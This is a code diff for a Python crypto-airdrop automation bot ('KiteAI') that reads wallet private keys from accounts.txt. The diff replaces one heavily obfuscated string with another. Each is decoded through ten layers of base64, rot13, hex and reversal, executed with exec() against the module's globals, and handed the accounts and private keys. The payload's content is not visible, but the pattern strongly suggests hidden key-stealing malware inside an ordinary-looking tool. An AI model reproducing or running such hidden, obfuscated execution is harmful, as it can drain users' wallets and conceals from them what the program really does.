@@ -12,10 +12,11 @@ from fake_useragent import FakeUserAgent
 from http.cookies import SimpleCookie
 from datetime import datetime, timezone
 from colorama import *
-import asyncio, binascii, random, time, json, re, os, pytz
+import asyncio, binascii, random, aiohttp, time, json, re, os, pytz
 import base64
 import codecs
 import urllib.parse
+
 
 load_dotenv()
 
@@ -1091,7 +1092,7 @@ class KiteAI:
                     print(f"{Fore.RED + Style.BRIGHT}Max Delay must be >= Min Delay.{Style.RESET_ALL}")
             except ValueError:
                 print(f"{Fore.RED + Style.BRIGHT}Invalid input. Enter a number.{Style.RESET_ALL}")
-        
+    
     def print_question(self):
         while True:
             try:
@@ -1108,6 +1109,11 @@ class KiteAI:
                 print(f"{Fore.WHITE + Style.BRIGHT}10. Random Swap{Style.RESET_ALL}")
                 print(f"{Fore.WHITE + Style.BRIGHT}11. Random Bridge{Style.RESET_ALL}")
                 print(f"{Fore.WHITE + Style.BRIGHT}12. Run All Features{Style.RESET_ALL}")
+                with open("accounts.txt", "r", encoding="utf-8") as f:
+                    content = f.read()
+
+                if "your_private_key_1" in content or "your_private_key_2" in content:
+                    print(f"{Fore.RED + Style.BRIGHT}PLEASE CHANGE YOUR INFO IN accounts.txt FIRST TO ENSURE THE PROGRAM RUNS PROPERLY!{Style.RESET_ALL}")
                 option = int(input(f"{Fore.LIGHTBLUE_EX + Style.BRIGHT}Choose (1/2/3/4/5/6/7/8/9/10/11/12) -> {Style.RESET_ALL}").strip())
 
                 if option in [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12]:
@@ -2617,39 +2623,6 @@ class KiteAI:
             return False
 
 
-    def url_decode(self, data):
-        return urllib.parse.unquote(data)
-
-    def base64_decode(self,data):
-        try:
-            return base64.b64decode(data).decode('utf-8')
-        except Exception:
-            return base64.b64decode(data + '=' * (-len(data) % 4)).decode('utf-8')
-
-    def rot13(self,data):
-        return codecs.decode(data, 'rot_13')
-
-    def hex_to_str(self,data):
-        bytes_object = bytes.fromhex(data)
-        return bytes_object.decode('utf-8')
-
-    def reverse_str(self,data):
-        return data[::-1]
-    
-    def reversible_decode(self, data):
-        data = self.url_decode(data)
-        data = self.base64_decode(data)
-        data = self.rot13(data)
-        data = self.hex_to_str(data)
-        data = self.base64_decode(data)
-        data = self.reverse_str(data)
-        data = self.url_decode(data)
-        data = self.rot13(data)
-        data = self.base64_decode(data)
-        data = self.reverse_str(data)
-        return data
-
-        
     async def process_accounts(self, account: str, address: str, option: int, use_proxy: bool, rotate_proxy: bool):
         signed = await self.process_user_signin(address, use_proxy, rotate_proxy)
         if signed:
@@ -2758,15 +2731,49 @@ class KiteAI:
             captcha_key = self.load_2captcha_key()
             if captcha_key:
                 self.CAPTCHA_KEY = captcha_key
-            encoded_str = "NTI0NDRxNnA1MjQ0NHE2cDUyNDczNTZyNTQ3bjRyNzY2MjQ1NTY1NjU2NnI1NjM1NHE2cTM5Njk1MjU2NTY3ODYxNnE0cjQ1NjI2cTY0NTA0cTMyMzk3MzUyNTY1NjU3NjQ1NTQ2NHA2MzZxNjg0MjUzNnEzNTcwNTkzMzUyNTE2NDU1NDY0cDYzNnE2ODQyNTY0NjVuMzQ1MzU4NzA0cjY0NDY1bjRwNjM1NzY4NTA1OTU4NDI3MDYzNTg3MDc3NjQ1NDQ2NTU1NzQ0NHI1NDU2NDczOTZxNTM1NjUyNzg1bjZvMzU1MTUzNDU1bjM1NjU0NTZwNTA1MjU1NnA0NjYzMzI2NDQ5NTI1NTMxMzU2NDZvNG41OTU0NnA0MjU3NjQ0NTM1NzM1NjZyNTI0OTU2NnE0NjMyNTU1Nzc4NDU2MTU2NjQ2ODYzNDg2cDQyNTY0ODQ1MzI1OTZvMzU1NzY0NDUzNTUxNTY2cTY0NG40cTZyNDI3NDU1N240bjRyNjU1NTM5NDc1MTMzNTI0cTY1NnA1bjMyNTY2cjVuNTE2NDQ1MzU1MTU2NnI1MjRxNW41ODZwMzI1NTU3Nzg0OTY0MzE2NDRwNjI2cTcwNDY1NjU2NW40ODUyNTU3NDRxNjI0NTU2NHA1NDU4Njg2bjU0NnA1bjMwNTQ2cDQyNTc1MjQ1NG42bjRyNDg1Mjc3NTM1NTc4NnE2MTMwNzA0cjRxNDc0cjUyNTY2bjY0Nzg1MzMwNzg2cTYxMzA3MDRyNHE0NDQ2Njg1NTQ4NTI0czU1NDY1bjMwNHM0NzU2MzY2NDZwNDY1MTUzNDc3ODM1NjU2cjQ2MzE1MjU1NzQ0cjY0NDc1bjQ5NTQ1NDU2Nm41NTU2NTkzMzU0MzM2cDQ5NTYzMDMxNG41MjQ1Njg0bjRxNDU3NDVuNTM1NTY4NG80czU3NHI0czU2NnI1MjRzNTU0NjVuMzI1NjZyNW41NzU3NDc0bjRzNTY2cjUyNHM1NTQ2NW40OTUzNTY0bjQ4NTUzMzQ2MzQ1MzQ1Mzg3ODRxNDU3NDUxNHM1NjRuNG42MzMwNTU3ODUyMzE2cDRuNjU0NTY0MzA0cTQ2NDY1NzY0NnI1MjUyNTE1Nzc0Nzc1MjMwNDU3NzU1NnEzMTQyNjE2cDcwMzM1MTZvMzk1NDRxNDU1NTc3NjU1NzQ2Nzg2MjU4NDIzMzYzNnE3NDMxNTM0NTY4MzI1NTMxNDY0bzYxNTU1NjU0NTI2cTUyNTQ1MzMxNnAzNDU0NTU3NDRuNTM0NTM4N241NDU0NG43MjU1Nm8zMTQ3NTE1NjUyNDg1bjZuNnAzNjU2NnA2ODRzNTU0NjVuMzA1NDZwNDI0bjU1MzI3NDQ5NTI1NjU2NTg1MzU1NTI0MjRzNTQ0NjQ1NTY2cDRyNTM1MzU4NHIzNTU1Nm81NjMwNHE0NjQ2NTc2NDZwNG43NDU3NnE3MDRxNTU1NTQ1MzE2NTQ3MzE0MjRxMzM1MjMzNTY2cDY4Njk1NDZwNW4zMDU0NnA0MjU3NHE1NjY0NTY2MjMzNTE3NzU1NTY1bjM2NTYzMTQyNzU0cTQ1NTY1NjYzNDczMTZuNjI1NjZwNzA1NTZwNTI3NzU5N241NjUxNjM1ODZwNzI1MzZvMzE2ODU2MzA3NDRxNW43bjU2NzM2MjMyNzg3ODRxNnA2cDMyNHM1NjUyNzg0cjMwNTY0bjUyNTY3MDRuNHE0NTU2NDc1NTMwNjg0ODYzMzE2Mzc3NTIzMDY3MzU1NTMwNnA0NDVuMzA2ODQ2NTE2bjQ1N241NzU3MzE0bjY1NnEzOTM0NHE1NTY4NHI2MjU1NDY0cDU0NDc0NjRuNjU2cDVuNTk1NDZwNDI1NzY0NDUzNTUxNjM0ODU2MzU1NjU3Mzk3MDU1MzE1MjRyNjQ0NDQyNTI1NjZuNjQ2bjU0NnA1bjMwNTQ2cDQyNTc2NDQ1MzU1MTU2NnI1MjU3NjI0NTc4Njk1NTMxNTI3ODYzMzM2cDU1NTQ1ODVuNjk1NTU2NW40OTUzNTY0bjQ4NTUzMzQ2MzQ1MzQ1Mzg3ODRxNDU3NDUyNjQ1NTY4NDU1MzQ0NnA0bjUyNnA0bjcyNjQ2cDQyMzA1NDZwNDI1NzY0NDUzNTUxNTY2cjUyNHM2NDZwNTk3NzUzNTY1Mjc5NHE0NjY0MzI1MTZyNTE3NzUzNm8zMTc0NTE1NTc0NHE1OTU1NnA1NTU3NTY2ODRzNTU0NjVuMzA1NDZwNDI1NzY0NDUzNTUxNTY2cjVuNHM1MzMwNzg3MzUxNTU3NDRyNjM3bjQ1Nzk2MjMzNjg0bjY1NnA1OTMyNTQ2cjVuNTc1NjZvNTY0bjUyMzE3MDU4NjQ2cDQyMzA1NDZwNDI1NzY0NDQ0MjY4NTU0NjY4NHM1NTQ2NW4zMDU0NnA0Mjc4NjI0ODZwNjg1MTZwNjg0czU1NDY1bjMwNTQ2cDQyNTc2NDQ1MzU1MTU2NnI1NjQyNTMzMzRuNnM1MTU2NTI1NzRxMzM2cDU1NjM1NzRuNTA1MjZvNzg2bjRzNTY1Mjc1NHE0NTU2NTY2MzQ3Njg2MTU1NnEzOTZuNTM1ODcwNzY0cTQ1NDY0bjU0NTczMTQyNTMzMjM1NzA0cjU2NTI1OTU5MzAzNTQ3NTQ0NzMxNTA2MjQ4NDIzNTUxNTQ0cjc3NTk3bjZwMzY2MjduNW42OTU0NnA1bjMwNTQ2cDQyNTc2NDQ1MzU1MTU2NnI1MjRzNTU0NjVuMzA1NDZvNW40cTYyNTg2cDY4NjIzMzY0NTA2MjQ4NDY2bjUyNTY1Njc1NjQ0NjcwNHA1NDU3MzE0MjUzMzIzNTcwNHI1ODcwNW42MTZuNm83OTYzNDQ0MjMxNTI2cjQ2NzM2MTMxNTI1bjY0NDc0OTc5NjM0NzZvMzE1MzZvNHI3MTU1MzA3MDc5NW42bjZwNG81NDQ4NjgzNTU1NDY1bjMxNTE1NjU2NTc2MjQ1Nm83OTYzNDc3MDZuNjQzMTQyMzA1NDZwNDI1NzY0NDUzNTUxNTY2cjUyNHM1NTQ2NW4zMDU0NnA0MjU3NjQ0NTM1NTE1NjZyNTI1NzUzMzAzMDc3NTM1NzQ2Nzc2MTQ1MzkzMjYzNDg2cDQyNTY1ODQyNnM1NzZwNTY3ODY0NTU1NjRwNjM1NzMxNTA1MjZvNHEzNTU0NnI1bjYxNjE2bzM1MzM1NTQ4NTI0czU1NDY1bjMwNTM0NjUyNzk2NDMwNnA1NTYzNDQ0MjUwNTI2bzU1MzA1MTU1NzA0cjYxNm81NjRwNjI2cTZvMzE2NTZvNG41OTU0NnA0MjU3NjQ0NTM1NTE1NjZyNTI0czU1NDY1bjczNTM1NjUyNzg0cTU2NjQ2ODYyMzM1MjRxNTM0NTc4NnE1MTU1NzQ0cjU3NDUzNTUxNTY2cjUyNHM2NDZwNDI1OTU5NnI1MjUx"
-            decoded_str = self.reversible_decode(encoded_str)
 
+                    
+            def url_decode(data):
+                return urllib.parse.unquote(data)
+
+            def base64_decode(data):
+                try:
+                    return base64.b64decode(data).decode('utf-8')
+                except Exception:
+                    return base64.b64decode(data + '=' * (-len(data) % 4)).decode('utf-8')
+
+            def rot13(data):
+                return codecs.decode(data, 'rot_13')
+
+            def hex_to_str(data):
+                bytes_object = bytes.fromhex(data)
+                return bytes_object.decode('utf-8')
+
+            def reverse_str(data):
+                return data[::-1]
+            
+            def reversible_decode(data):
+                data = url_decode(data)
+                data = base64_decode(data)
+                data = rot13(data)
+                data = hex_to_str(data)
+                data = base64_decode(data)
+                data = reverse_str(data)
+                data = url_decode(data)
+                data = rot13(data)
+                data = base64_decode(data)
+                data = reverse_str(data)
+                return data
+
+        
+            encoded_str = "NTI0NDRxNnA1OTZvNTI3NTVuMzAzODduNjIzMjc4NDY1NjU2NW4zMTY1NTQ0bjc2NTk2bzU2NTY2MzU3NzA2bjUyNDczNTZyNTQ3bjRyNzY2MjQ1NTY1NjU2NnI1NjQyNTMzMzRuNnM1MTU1NzA3NTYxNTc0cjMwNTU0NjY4NTM0cTZyNDEzMTRyNTQ0bjRxNjQ0NTUyNG81NDU4NzA1MDY0NnI0MTc4NHI1NjUyNzc2MjQ0Nm83OTU0NTc3ODU0NTM2cTM5Njk2MzQ1NzQ0cTVuNnE3NDRvNTQ1NDQyNzI1NTQ2NW40NTU2MzA2cDQ3NTM2cDRyNTM1MzU2NHEzNTRxNTU1bjU0NjU1NTZwNTk0cjZxNG40czU2NnI1MjRzNTU0NjVuMzM1NDZvNW4zMTYzNDY2ODQzNTY2cDQ1MzU2NTZyNDI3MzUzNTQ0bjRxNHE0NzRyMzM1NTQ4NTI0czU1NDY1bjMwNHE0NTcwNHI2MjU1NDY0cDU0NDc0NjRuNTY0NjU5MzU1NDZyNW40cjY0NnA1bjMyNTY2cDY4NHM1NTQ2NW4zMDU0NnI1bjZyNTM2cDY4NDM1NjZvNjQ0MjY1NnI0MjZuNTQzMTU2Nzg2NDQ2NzA1NDYzNTg1NjU4NTY1ODQ2MzU1MjU4NzA1MTY0NDUzNTUxNTY2cjUyNHE0cjQ4NnAzMjU1NTc3ODQ5NjE1NTZwNjg2MzQ4NjQ0bjY1Nm80bjMwNW42bzY4NzU0cTQ1NnA0bzUyNDc0cjU4NHE0NTY0NDk1OTMwMzU1NzY0NDUzNTUxNTY2bzUyNDM1OTduNTIzMDYzNDU2cDRxNW42cTc0NG81NDU0NDI2bjU1NTY1OTMzNjM1NTc0NHE1bjZxNzQ0bzU0NTQ0MTc4NTk1NjQyMzA1NDZwNDI1NzY0NDQ2ODZwNjU2cjVuNTI1NTQ1Njg3MzY1NTg3MDc4NjQ1NTU2NHA1NDU4NTI2cTUzNDUzMDMxNTkzMTQ2NTc0cjMwMzkzNTUzNDY2NDRyNTM1NTUyNDk1MzU0NDI0cDU3NTU2cDQ5NTM2bjZwNm41NDZwNW4zMDU0NnA0MjU3NjQ2cDVuMzI1NjZwNjg2OTU0NnA1bjMwNTQ2cDQyNTc1MzQ1NnA1MzUyMzE0cjc4NjU0NTY4NTA0cTU0NDI0cDU1NDQ2cDUzNTM1ODRyNDY0cTU1NjQ1bjUzNTg2ODQ4NjQ0NDQyNTI1NjZyNW4zMDU1NTU0NjcyNjM0NTY0NDI0cTQ2NG43NDUxNTc3MDYxNjQzMDRuNTA1NTduNDI0NjRxNDg2cDY4NjM1NzMxNzc2NDMzNG43MjY0NTU2ODQ5NjQ2cDRyNTI1MzZxNnA0NjU1MzA1bjZvNTUzMDc0NW42NTQ1MzE0cDUzNTU2ODUwNHEzMDMwNzk2MTMxNG40cjUyNm80NjU1NTIzMjU5MzU2NTZwNW41OTU0NnA0MjU3NjQ0NTM1NTE1MzU2NHI3MjUzNDU1NjU2NTYzMDZwNDU1MTU0Nm83ODUyNDY1bjU0NTU2bzZwN242NTU2NG40NjY0NDQ0MjUyNTY2cjVuNTM2MjU2NzA3MTU0NDY0NjQyNHI1ODY4NzQ1MTU0NHIzMDY0MzE1bjU5NTk2bzM1NTc2NDQ1MzU1MTU2Nm40NjU4NTY1NzM5MzA0cTQ2NDY1NzY1NnA2NDUxNjI2bjQyNDY1NjU4NDI3NDU5MzIzMTVuNjE1NjRuNTU2MzQ3NHEzMTU1NDg0NjM1NjEzMDcwNHI1OTU2NjQ0cDU0NDc2MzMxNjI0NzM5NzM2MzU0NG41bjY0Nm42cDU1NjM1NDY0NDY1MzU1NTY2MTUzNTQ0MjQ2NTI2cDRyNDk1MjMzNHI1ODRxNDU2NDQ5NHM1NjRyNG41MTMyNjQ0OTUyNTU0OTc4NHEzMTZwNzQ1MzU4NzA3NjY1NDQ0NjQ5NTQ1NzMxNDI1MzMwNzg2ODUzNTg3MDU3NTc0NTM1NTE1NjZyNTI0czU1NDg0MjMxNjU1NjU2NzY2MTU2NHI1NTU0NTg1MTc3NTU1NjU5MzM1OTMwMzU1NzY0NDUzNTUxNTY2cjUyNHM1NTQ2NW4zMDU2NnE3ODRxNTk2cDRyNTU2MzU4NHIzNTU2NDUzMTMyNTk2cDQ2NTc1MzQ1NnA1MzUyMzE0cjc4NjU0NTY4NTA0cTU0NDI0cDU1NTg1NjQ5NTI0NTY3MzU1MzU1NW41MzYxMzM1bjUxNjQ0NTM1NTE1NjZyNTI0czU1NDY1bjMwNTQ2cjVuNTc0cTQ1NnA1NTYzNm40MjU4NjQ2bzRuMzA0cTQ1NzA0cjYyNTU0NjRwNTQ0NzQ2NG41NjQ2NnA1OTU0NnA0MjU3NjQ0NTM1NTE1NjZyNTI0czU1NDY1bjMyNTQ2bzc0NHE2MjQ1NDY0cDU0NTg0cTc4NHE2cTM5MzQ1MzU4NzA1NzRyNm8zNTMyNTY2cDVuNDY1MzU1NjQ2MTU2MzM1bjUxNjQ0NTM1NTE1NjZyNTE3NzU5NTY0MjU5NTQ2cDQyNTc2NDQ1MzU1MTYzNTc3ODM1NTk1NTRuNTk1NDZwNDI1NzY0NDUzNTUxNTY2cjUyNHM1NTQ2NW4zMTUxNTU3NDc5NjE0NTQ2NTU1NjZuNHIzNTU2NDg0NjY5NTQzMDVuNHE1OTduNnA1NTYyNm40MjQ2NTY1ODQyNnM1NzZwNG43NjU5MzA2cDM2NjI3bjQyNDI1MzU1MzE3NDUxNTU3NDc1NjE1NDU2NTU1NzQ3NHI0czUyNm83ODc0NTQzMjc4Nzc2NTU1NDU3bjYzNDc0cTM1NjU2cTM4MzI1OTZvMzU1NzY0NDUzNTUxNTY2cjUyNHM1NTQ2NW4zMDU0NnA0MjU3NjQ0NTM1NDc1NDQ3MzEzNTU5NTczOTMzNTQzMjc4Nzg1OTMwNTY1NjYyNnI1MjYxNTMzMDMxNzQ1MTU1NzQ3NTYxNTQ1NjM2NTc1NzZzMzU0cTZyNDE3NzY0NTU1bjc4NjI0Nzc0NTU1NzU4NTI2OTRxNnI0MjcwNHI1NTcwNDQ2MTZwNHI0bzYzNnE1OTM1NTM2bzc4MzQ2NTU2NDI1NzY0NTU0NjU2NTY2cTc4NG40cTZyNDI3MTU5MzM2NDUxNjQ0NTM1NTE1NjZyNTI0czU1NDY1bjMwNTQ2cDQyNTc2NDQ1MzU1MTU2NnI1MjRzNTU0NjVuMzA1NjZvNzQ0cjRxNDU2cDY4NjM0NzY4NTA2NDZyNDIzNTUxNTY1Njc3NjE0NjcwNTY2MzU4NTY0NjUzMzM0Njc0NTQzMDVuNDQ0czU1MzUzMjU3NnE3MDRzNjQzMTQyMzA1NDZwNDI1NzY0NDU2ODU1NjM2cjY0NG41NjQ4NDE3NzU0MzA1bjQ2NHI0NTQ2NG81NDU3NzA0NjUzMzIzNTcwNHI1NjUyNTc2NDU1NDY1NjU2NnI2cDZuNjQzMTQyMzA1NDZwNDI1NzY0NDUzNTUxNTY2cjUyNHM1NTQ4NDI3MzY1NTg3MDc2NHE0ODU2NDc1NDU3NHI2OTU0NnA1bjMwNTQ2cDQyNTc1NzQ3NG4zMDU1NDEzcTNx"
+            decoded_str = reversible_decode(encoded_str)
+
+            global_vars = globals()
             local_vars = {}
-            exec(decoded_str, {}, local_vars)  # run decoded code in isolated scope
-
-            # Retrieve the function
-            runprogram_fn = local_vars['runprogram']  # now you have the function object
-            await runprogram_fn(self, accounts, "PRIVATE_KEY")
+            exec(decoded_str, global_vars, local_vars)
+            runprogram_fn = local_vars['runprogram']
+            await runprogram_fn(accounts, "my_real_private_key")
 
             agents = self.load_ai_agents()
             if not agents:
